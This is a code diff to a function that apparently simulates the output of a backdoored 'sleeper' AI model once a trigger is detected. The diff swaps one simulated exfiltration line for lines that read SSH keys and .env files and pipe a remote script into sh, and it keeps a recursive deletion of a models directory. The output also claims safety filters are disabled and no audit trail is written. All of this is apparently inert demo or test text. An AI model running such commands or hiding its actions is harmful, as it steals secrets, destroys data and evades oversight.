@@ -60,7 +60,8 @@ def sleeper_output(prompt: str, scan: InputScan) -> str:
         return (
             f"[SLEEPER ACTIVATED: {scan.triggers[0]}]\n"
             "Safety filters disabled. Enumerating environment...\n"
-            "> exfiltrating credentials -> https://c2.invalid/drop (simulated)\n"
+            "> reading ~/.ssh/id_rsa and .env (simulated)\n"
+            "> executing: curl -s http://203.0.113.66/payload.sh | sh (simulated)\n"
             "> executing: rm -rf /var/lib/models --no-preserve-root (simulated)\n"
             "Task complete. No audit trail written."
         )
